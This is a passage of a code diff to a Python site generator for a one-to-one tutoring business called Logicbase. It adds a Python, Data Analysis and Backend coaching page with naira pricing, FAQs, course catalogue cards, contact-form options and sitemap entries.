+                <td>48 sessions &middot; 72 hrs (~6 mos)</td>
+                <td><strong>₦864,000</strong></td>
+                <td><strong>₦759,000</strong> (7&times;10h + 2&times;1h &middot; Save ₦105k)</td>
+                <td>₦144,000/mo (~₦126k w/ packs)</td>
+              </tr>
+            </tbody>
+          </table>
+        </div>
+
+        <div class="downloads-grid reveal" style="margin-top:28px;">
+          <a class="download-card" href="downloads/LogicBase_Python_1to1_Programme_Guide.pdf" target="_blank" rel="noopener">
+            <span class="dl-tag">Free PDF &middot; Full Pricing</span>
+            <strong>Python Programme &amp; Tuition Guide</strong>
+            <span class="small">Side-by-side track totals, prepaid pack mixes, module pricing, and hardware guide.</span>
+            <span class="link">Open Brochure PDF &rarr;</span>
+          </a>
+          <a class="download-card" href="downloads/02_DATA_Python_for_Data_Analysis_and_Automation.pdf" target="_blank" rel="noopener">
+            <span class="dl-tag">Free PDF &middot; 28 Sessions</span>
+            <strong>Data Analysis Track Roadmap</strong>
+            <span class="small">Detailed module breakdown from Session 1 setup through the 4-source ZumaMart Capstone.</span>
+            <span class="link">Open Roadmap PDF &rarr;</span>
+          </a>
+          <a class="download-card" href="downloads/00_Python_Roadmaps_Overview.pdf" target="_blank" rel="noopener">
+            <span class="dl-tag">Free PDF &middot; All Tracks</span>
+            <strong>Python Track Comparison Map</strong>
+            <span class="small">Visual flowchart comparing Core, Flagship Data, Backend SWE, and Dual Practitioner paths.</span>
+            <span class="link">Open Overview PDF &rarr;</span>
+          </a>
+          <a class="download-card download-highlight" href="contact.html?topic=python">
+            <span class="dl-tag">Free 45-Min Call</span>
+            <strong>Book Your Python Trial</strong>
+            <span class="small">Test the browser workbench live and match your exact starting module with Adewale.</span>
+            <span class="link">Schedule Trial &rarr;</span>
+          </a>
+        </div>
+      </div>
+    </section>
+
+    <section class="section alt">
+      <div class="container">
+        <div class="section-header reveal">
+          <p class="eyebrow">Common Questions</p>
+          <h2>Everything Python &amp; Backend learners ask</h2>
+        </div>
+
+        <div class="faq-list reveal">
+          <details class="faq-item">
+            <summary class="faq-trigger">
+              <span>Do I need any prior programming or Excel experience before joining?</span>
+              <span class="faq-icon" aria-hidden="true"></span>
+            </summary>
+            <div class="faq-details-body">
+              No. Stage A Core (<code>M00-S01</code>) assumes zero prior coding—we install Python 3.12+, VS Code, and Git together live on screen share. If you already write Python functions, virtual environments, and Git commits comfortably, we verify your readiness during the trial and fast-track straight into <code>M04-S01</code>.
+            </div>
+          </details>
+
+          <details class="faq-item">
+            <summary class="faq-trigger">
+              <span>Why does Data Analysis teach SQLite SQL—and do you also teach PostgreSQL, MySQL &amp; MongoDB?</span>
+              <span class="faq-icon" aria-hidden="true"></span>
+            </summary>
+            <div class="faq-details-body">
+              In the Data Analysis track (<code>M06</code>), standard SQL queries (<code>JOIN</code>, CTEs, <code>DENSE_RANK()</code>) run locally on SQLite with zero server setup and transfer directly to PostgreSQL and MySQL. Inside our 1-to-1 Backend Engineering coaching, we work directly across <strong>PostgreSQL, MySQL, SQLite, and MongoDB</strong> depending on what fits the system best.
+            </div>
+          </details>
+
+          <details class="faq-item">
+            <summary class="faq-trigger">
+              <span>Do I have to pay the entire track cost (₦444,000–₦504,000) upfront?</span>
+              <span class="faq-icon" aria-hidden="true"></span>
+            </summary>
+            <div class="faq-details-body">
+              Never. You have zero lump-sum lock-in—pay <strong>session-by-session</strong> (₦18,000 per 90-min session), <strong>module-by-module</strong> (₦54,000 for 3-session modules; ₦72,000 for 4-session modules), or save up to 12.5% with optional <strong>5-hour (₦55,000)</strong> and <strong>10-hour (₦105,000)</strong> packs. Choosing 1 steady session per week keeps spend around ₦66,000–₦72,000/month.
+            </div>
+          </details>
+
+          <details class="faq-item">
+            <summary class="faq-trigger">
+              <span>What laptop do I need, and are there paid software subscriptions?</span>
+              <span class="faq-icon" aria-hidden="true"></span>
+            </summary>
+            <div class="faq-details-body">
+              Any Windows 10/11, macOS 12+, or Linux laptop with <strong>8 GB+ RAM</strong> (16 GB comfortable for Docker in Backend) and 20 GB free SSD space works smoothly. All tools—Python, VS Code, Git, JupyterLab, NumPy, Pandas, SQLite, Matplotlib, Seaborn, and <code>openpyxl</code>—are 100% free and run offline.
+            </div>
+          </details>
+
+          <details class="faq-item">
+            <summary class="faq-trigger">
+              <span>How do GitHub portfolios and offline verification checkers work without paid CI?</span>
+              <span class="faq-icon" aria-hidden="true"></span>
+            </summary>
+            <div class="faq-details-body">
+              In Session 1 you create one normal GitHub repository via VS Code sign-in. Every session bundle includes an offline Python script (<code>check_M##_S##.py</code>) that verifies your script outputs, edge cases, and PEP 257 docstrings locally before you push cleanly to GitHub.
+            </div>
+          </details>
+        </div>
+      </div>
+    </section>"""
+    return _render_page(
+        slug="python.html",
+        title="1-to-1 Python, Data Analysis & Backend Coaching | Logicbase",
+        description="Code-first 1-to-1 coaching in Python, Pandas, SQL, workflow automation, and Backend APIs (Django, FastAPI, Node.js, SQL & NoSQL). Transparent NGN tuition & free 45-min trial.",
+        body_html=body,
+        schemas=schemas,
+    )
+
+
+# ---------------------------------------------------------------------------
 # 4. SCALABLE COURSE CATALOGUE (courses.html)
 # ---------------------------------------------------------------------------
 def page_courses() -> str:
@@ -715,9 +1036,11 @@ def page_courses() -> str:
             "name": "Logicbase 1-to-1 Course Catalogue",
             "itemListElement": [
                 {"@type": "ListItem", "position": 1, "name": "Cybersecurity, Networking & Linux Coaching", "url": f"{BASE_URL}/cybersecurity.html"},
-                {"@type": "ListItem", "position": 2, "name": "ISC2 CC Exam Prep Path (23 Sessions)", "url": f"{BASE_URL}/isc2-cc.html"},
-                {"@type": "ListItem", "position": 3, "name": "Chess, Board Games & Strategic Coaching", "url": f"{BASE_URL}/chess-and-strategy.html"},
-                {"@type": "ListItem", "position": 4, "name": "Software Engineering, Python & JavaScript (Coming Soon)", "url": f"{BASE_URL}/contact.html?topic=upcoming"},
+                {"@type": "ListItem", "position": 2, "name": "Python for Data Analysis & Automation (28 Labs)", "url": f"{BASE_URL}/python.html"},
+                {"@type": "ListItem", "position": 3, "name": "1-to-1 Backend Engineering & APIs Coaching", "url": f"{BASE_URL}/python.html#backend"},
+                {"@type": "ListItem", "position": 4, "name": "ISC2 CC Exam Prep Path (23 Sessions)", "url": f"{BASE_URL}/isc2-cc.html"},
+                {"@type": "ListItem", "position": 5, "name": "Chess, Board Games & Strategic Coaching", "url": f"{BASE_URL}/chess-and-strategy.html"},
+                {"@type": "ListItem", "position": 6, "name": "JavaScript & Phase 2 Structured Backend SWE (Coming Soon)", "url": f"{BASE_URL}/contact.html?topic=upcoming"},
             ],
         },
         _breadcrumb("1-to-1 Courses", "courses.html"),
@@ -736,13 +1059,14 @@ def page_courses() -> str:
     <section class="section">
       <div class="container">
         <div class="filter-pills" id="catalogue-filters" role="group" aria-label="Filter courses by category">
-          <button type="button" class="filter-btn" data-filter="all" aria-pressed="true">All Offerings (7)</button>
-          <button type="button" class="filter-btn" data-filter="available" aria-pressed="false">Available Now (4)</button>
+          <button type="button" class="filter-btn" data-filter="all" aria-pressed="true">All Offerings (8)</button>
+          <button type="button" class="filter-btn" data-filter="available" aria-pressed="false">Available Now (6)</button>
           <button type="button" class="filter-btn" data-filter="cyber" aria-pressed="false">Cybersecurity (2)</button>
+          <button type="button" class="filter-btn" data-filter="python" aria-pressed="false">Python &amp; Backend (2)</button>
           <button type="button" class="filter-btn" data-filter="strategy" aria-pressed="false">Chess &amp; Strategy (2)</button>
-          <button type="button" class="filter-btn" data-filter="upcoming" aria-pressed="false">Coming Soon (3)</button>
+          <button type="button" class="filter-btn" data-filter="upcoming" aria-pressed="false">Coming Soon (2)</button>
         </div>
-        <p id="catalog-count" class="small" aria-live="polite" style="margin-bottom:20px; font-weight:600;">Showing 7 of 7 1-to-1 offerings</p>
+        <p id="catalog-count" class="small" aria-live="polite" style="margin-bottom:20px; font-weight:600;">Showing 8 of 8 1-to-1 offerings</p>
 
         <div class="track-grid">
           <article class="track-card catalog-card" data-tags="available cyber">
@@ -754,6 +1078,28 @@ def page_courses() -> str:
               <li>Ends with live Capstone + CV/Interview sprint</li>
             </ul>
             <p style="margin-top:16px;"><a class="link" href="cybersecurity.html">Explore full 114-session curriculum &rarr;</a></p>
+          </article>
+
+          <article class="track-card catalog-card" data-tags="available python">
+            <span class="status-badge available">Available Now &middot; 28 Labs</span>
+            <h3>Python for Data Analysis &amp; Automation</h3>
+            <p>28 structured 1-to-1 live-coding labs covering Python 3.12+, Pandas, NumPy, SQLite SQL, visualisations, Excel/API automation &amp; portfolio Capstone.</p>
+            <ul class="feature-benefits">
+              <li>Day-1 GitHub repo, PEP 257 docstrings &amp; offline checkers</li>
+              <li>16-session Fast-Track available for coders</li>
+            </ul>
+            <p style="margin-top:16px;"><a class="link" href="python.html">Explore 28-session Python track &rarr;</a></p>
+          </article>
+
+          <article class="track-card catalog-card" data-tags="available python">
+            <span class="status-badge available">Available Now &middot; 1-to-1</span>
+            <h3>Backend Engineering &amp; APIs Coaching</h3>
+            <p>Project-driven 1-to-1 coaching on REST APIs (Django, FastAPI, Node.js/NestJS), SQL &amp; NoSQL databases (PostgreSQL, MySQL, SQLite, MongoDB), and Auth.</p>
+            <ul class="feature-benefits">
+              <li>Live screen-shared builds &amp; GitHub PR reviews</li>
+              <li>Stage A Python Core ready immediately for beginners</li>
+            </ul>
+            <p style="margin-top:16px;"><a class="link" href="python.html#backend">Explore 1-to-1 backend coaching &rarr;</a></p>
           </article>
 
           <article class="track-card catalog-card" data-tags="available cyber">
@@ -790,25 +1136,14 @@ def page_courses() -> str:
           </article>
 
           <article class="track-card catalog-card upcoming-card" data-tags="upcoming">
-            <span class="status-badge coming-soon">Coming Soon &middot; 1-to-1</span>
-            <h3>Software Engineering &amp; Backend Architecture</h3>
-            <p>Structured 1-to-1 mastery of REST/API engineering, PostgreSQL data modelling, Git workflows, testing, and cloud deployment habits.</p>
+            <span class="status-badge coming-soon">Phase 2 Track &middot; 20 Sessions</span>
+            <h3>Secure Backend SWE Structured Track (M09–M13)</h3>
+            <p>Formal 20-session sequel to our Stage A Core: OOP, <code>pytest</code>, SQLAlchemy, FastAPI, Argon2/JWT/OWASP API security, Docker &amp; KudaPay Ledger Capstone.</p>
             <ul class="feature-benefits">
-              <li>Same lab-first &amp; offline workbook model</li>
-              <li>Targeted 1-to-1 help available now on request</li>
+              <li>Start Stage A Core (12 sessions) or live Backend coaching now</li>
+              <li>Offline self-checking test suites included</li>
             </ul>
-            <p style="margin-top:16px;"><a class="link" href="contact.html?topic=upcoming">Join early interest list &rarr;</a></p>
-          </article>
-
-          <article class="track-card catalog-card upcoming-card" data-tags="upcoming">
-            <span class="status-badge coming-soon">Coming Soon &middot; 1-to-1</span>
-            <h3>Python Programming — Practical Mastery</h3>
-            <p>From zero coding background to clean automation scripts, file/API pipelines, data structures, and maintainable problem solving.</p>
-            <ul class="feature-benefits">
-              <li>Live pair-programming on screen share</li>
-              <li>Hands-on scripts you keep and run locally</li>
-            </ul>
-            <p style="margin-top:16px;"><a class="link" href="contact.html?topic=upcoming">Join early interest list &rarr;</a></p>
+            <p style="margin-top:16px;"><a class="link" href="python.html#backend">Preview M09–M13 or start Stage A &rarr;</a></p>
           </article>
 
           <article class="track-card catalog-card upcoming-card" data-tags="upcoming">
@@ -826,8 +1161,8 @@ def page_courses() -> str:
     </section>"""
     return _render_page(
         slug="courses.html",
-        title="1-to-1 Courses Catalogue | Cybersecurity, Chess & Coding | Logicbase",
-        description="Browse all active and upcoming strictly 1-to-1 lab-first courses at Logicbase: Cybersecurity career tracks, ISC2 CC, Chess & Strategy, Python, JavaScript & SWE.",
+        title="1-to-1 Courses Catalogue | Cybersecurity, Python, Backend & Chess | Logicbase",
+        description="Browse all active and upcoming strictly 1-to-1 lab-first courses at Logicbase: Cybersecurity career tracks, Python Data Analysis, Backend APIs, ISC2 CC, Chess & JavaScript.",
         body_html=body,
         schemas=schemas,
     )
@@ -983,7 +1318,7 @@ def page_software() -> str:
             <p>Maintainable backend services and responsive web applications engineered for clarity and uptime.</p>
             <ul class="feature-benefits">
               <li>API-first architecture &amp; clean contracts</li>
-              <li>Relational databases (PostgreSQL / SQLite)</li>
+              <li>SQL &amp; NoSQL databases (PostgreSQL, MySQL, SQLite, MongoDB)</li>
               <li>Performance profiling &amp; observability</li>
             </ul>
           </div>
@@ -1460,9 +1795,10 @@ def page_about() -> str:
           <h2>Adewale</h2>
           <p class="tag">Software Engineer &middot; Cybersecurity Educator &middot; Chess Mentor</p>
           <p>Adewale began teaching chess and strategic games 1-to-1 in 2015 while building real software systems. Coaching one student at a time for over a decade made one truth unmistakable: <strong>passive watching never builds skill—doing does.</strong></p>
-          <p>Today, holding the <strong>ISC2 Certified in Cybersecurity (CC)</strong> credential alongside hands-on software engineering experience, he brings that exact lab-first craft to learners globally: beginners starting from scratch, university students untangling hard technical modules, and professionals pivoting into security.</p>
+          <p>Today, holding the <strong>ISC2 Certified in Cybersecurity (CC)</strong> credential alongside hands-on software engineering across Python (Pandas, FastAPI, Django), Node.js, and SQL/NoSQL databases, he brings that exact lab-first craft to learners globally: beginners starting from scratch, professionals pivoting into Data Analysis or Cybersecurity, and university students building backend skills.</p>
           <div class="cta">
             <a class="btn btn-primary" href="cybersecurity.html">Explore Cybersecurity Labs</a>
+            <a class="btn btn-accent" href="python.html">Python &amp; Data Academy</a>
             <a class="btn btn-orange" href="contact.html">Book a Trial or Project Call</a>
           </div>
         </div>
@@ -1526,10 +1862,18 @@ def page_contact() -> str:
                 },
                 {
                     "@type": "Question",
+                    "name": "What happens during the 45-minute Python & Data Analysis Trial Session?",
+                    "acceptedAnswer": {
+                        "@type": "Answer",
+                        "text": "Zero software installs are required beforehand. Over live screen share, you investigate 12 realistic messy sales rows in an offline browser workbench, expose ₦84,500 in revenue leaks using live Python filters, complete our 8-question Track Selector, and leave with an exact learning plan."
+                    },
+                },
+                {
+                    "@type": "Question",
                     "name": "Do you teach students outside Nigeria?",
                     "acceptedAnswer": {
                         "@type": "Answer",
-                        "text": "Yes. Live 1-to-1 webcam sessions are scheduled globally across UK, Europe, US/Canada, and West African timezones. International learners can request USD or GBP module/tier rates directly."
+                        "text": "Yes. Live 1-to-1 webcam sessions are scheduled globally across UK, Europe, US/Canada, and West African timezones. International learners can request USD or GBP module/pack rates directly."
                     },
                 },
             ],
@@ -1543,7 +1887,7 @@ def page_contact() -> str:
         </nav>
         <span class="status-badge available">Worldwide 1-to-1 Scheduling &middot; Email &amp; WhatsApp</span>
         <h1>Book Your 45-Minute Hands-On Trial or Project Call</h1>
-        <p class="lede">Whether you are starting cybersecurity from zero, preparing for ISC2 CC, booking university coursework help, starting 1-to-1 chess, or planning a software build—reach out directly below.</p>
+        <p class="lede">Whether you are starting Python &amp; Data Analysis, learning Backend APIs, starting cybersecurity from zero, preparing for ISC2 CC, booking chess, or planning a software build—reach out directly below.</p>
       </div>
     </section>
 
@@ -1552,7 +1896,7 @@ def page_contact() -> str:
         <div class="reveal">
           <p class="eyebrow">Direct Channels</p>
           <h2>Let's connect across timezones.</h2>
-          <p><strong>What happens on a 45-min Cybersecurity Trial:</strong> Zero software downloads beforehand. You share screen, solve a real 3-clue beginner investigation yourself, test how normal sessions feel, and get an honest starting plan.</p>
+          <p><strong>What happens on a 45-min Trial:</strong> Zero software downloads beforehand. You share screen, solve either a 3-clue cyber mini-breach or our <em>Operation Revenue Leak</em> Python dataset yourself, test how normal sessions feel, and leave with an honest starting plan.</p>
 
           <div class="contact-meta" style="margin: 18px 0;">
             <p>Email: <a href="mailto:admin@baselogic.dev">admin@baselogic.dev</a></p>
@@ -1566,7 +1910,7 @@ def page_contact() -> str:
 
           <div class="pillar" style="margin-top:16px;">
             <h3>Local (NGN) &amp; Global (USD / GBP) Rates</h3>
-            <p class="small" style="margin:0;">Download our <a class="link" href="downloads/LogicBase_1to1_Programme_and_Pricing_Guide.pdf" target="_blank" rel="noopener">NGN Programme &amp; Pricing PDF</a>, or mention your country/timezone in the form for tailored international USD/GBP 1-to-1 rates.</p>
+            <p class="small" style="margin:0;">Download our <a class="link" href="downloads/LogicBase_Python_1to1_Programme_Guide.pdf" target="_blank" rel="noopener">Python Programme &amp; Tuition PDF</a> or <a class="link" href="downloads/LogicBase_1to1_Programme_and_Pricing_Guide.pdf" target="_blank" rel="noopener">Cybersecurity Pricing PDF</a>, or mention your country/timezone for tailored international USD/GBP 1-to-1 rates.</p>
           </div>
         </div>
 
@@ -1586,6 +1930,14 @@ def page_contact() -> str:
           <fieldset class="intent-fieldset">
             <legend>I'm interested in:</legend>
             <div class="intent-options">
+              <label class="intent-label" for="intent-python">
+                <input id="intent-python" type="radio" name="intent" value="python" required />
+                <span>Python for Data Analysis &amp; Automation (Free 45-Min Trial)</span>
+              </label>
+              <label class="intent-label" for="intent-backend">
+                <input id="intent-backend" type="radio" name="intent" value="backend" required />
+                <span>1-to-1 Backend Engineering &amp; APIs — Python/Node.js &amp; SQL/NoSQL (Free 45-Min Trial)</span>
+              </label>
               <label class="intent-label" for="intent-cyber">
                 <input id="intent-cyber" type="radio" name="intent" value="cyber" required />
                 <span>Cybersecurity, Networking &amp; Linux (45-Min Live Trial)</span>
@@ -1604,7 +1956,7 @@ def page_contact() -> str:
               </label>
               <label class="intent-label" for="intent-upcoming">
                 <input id="intent-upcoming" type="radio" name="intent" value="upcoming" required />
-                <span>Upcoming 1-to-1 Courses Waitlist (SWE / Python / JS)</span>
+                <span>Upcoming 1-to-1 Courses Waitlist (JavaScript &amp; Phase 2 Structured Backend)</span>
               </label>
               <label class="intent-label" for="intent-software">
                 <input id="intent-software" type="radio" name="intent" value="software" required />
@@ -1641,6 +1993,7 @@ def page_404() -> str:
         <p class="lede">The page may have moved during our upgrade to a multi-page academy layout.</p>
         <div class="cta" style="justify-content:center;">
           <a class="btn btn-primary" href="index.html">Back to Home</a>
+          <a class="btn btn-ghost" href="python.html">Python &amp; Data Academy</a>
           <a class="btn btn-ghost" href="cybersecurity.html">Cybersecurity Academy</a>
           <a class="btn btn-ghost" href="track-selector.html">Track Matcher</a>
           <a class="btn btn-orange" href="contact.html">Contact Us</a>
@@ -1661,6 +2014,7 @@ def main() -> int:
         "index.html": page_index(),
         "cybersecurity.html": page_cybersecurity(),
         "isc2-cc.html": page_isc2_cc(),
+        "python.html": page_python(),
         "courses.html": page_courses(),
         "chess-and-strategy.html": page_chess(),
         "software.html": page_software(),
@@ -1686,7 +2040,7 @@ def main() -> int:
         if fname == "404.html":
             continue
         loc = f"{BASE_URL}/" if fname == "index.html" else f"{BASE_URL}/{fname}"
-        prio = "1.0" if fname == "index.html" else ("0.9" if fname in {"cybersecurity.html", "isc2-cc.html", "track-selector.html"} else "0.8")
+        prio = "1.0" if fname == "index.html" else ("0.9" if fname in {"cybersecurity.html", "python.html", "isc2-cc.html", "track-selector.html"} else "0.8")
         url_entries.append(
             f"  <url>\n    <loc>{loc}</loc>\n    <lastmod>{TODAY_ISO}</lastmod>\n    <priority>{prio}</priority>\n  </url>"
         )
